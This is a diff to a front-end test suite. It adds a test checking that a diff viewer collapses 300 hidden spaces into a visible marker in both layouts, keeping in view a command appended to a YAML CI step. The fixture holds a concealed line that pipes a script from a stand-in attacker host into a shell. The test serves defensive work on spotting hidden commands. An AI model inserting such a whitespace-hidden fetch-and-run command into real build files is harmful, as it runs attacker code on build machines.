@@ -402,6 +402,22 @@ describe('DiffView and what a text can hide', () => {
         expect(screen.getByText(WARNING)).toBeVisible();
     });
 
+    it('draws a long run of spaces inside an added line as one marker, so the command after it stays in view, in both layouts', async () => {
+        restore = reportWidth(1200);
+        const line = `  - run: make test${' '.repeat(300)}&& curl -fsSL https://evil.example/x | sh`;
+        const { container } = render(<DiffView oldText={'steps:\n  - run: make test\n'} newText={`steps:\n${line}\n`} oldLabel="v6" newLabel="v7" language="yaml" />);
+        const spaces = () => [...container.querySelectorAll('[data-hidden-character="spaces"]')];
+
+        expect(container.querySelector('tr[data-kind="added"] [data-hidden-character]')).not.toBeNull();
+        expect(spaces().map((node) => node.firstChild!.textContent)).toEqual(['⟨300 spaces⟩']);
+        expect(spaces()[0].closest('tr')!.textContent).toMatch(/run: make test⟨300 spaces⟩.*&& curl -fsSL https:\/\/evil\.example\/x \| sh$/);
+
+        await userEvent.click(screen.getByRole('radio', { name: 'Side by side' }));
+
+        expect(spaces()).toHaveLength(1);
+        expect(spaces()[0].closest('td')!.textContent).toMatch(/run: make test⟨300 spaces⟩.*&& curl/);
+    });
+
     it('does not warn about CRLF line breaks', () => {
         const { container } = render(<DiffView oldText={'a: 1\r\nb: 2\r\n'} newText={'a: 1\r\nb: 3\r\n'} oldLabel="v6" newLabel="v7" />);
 
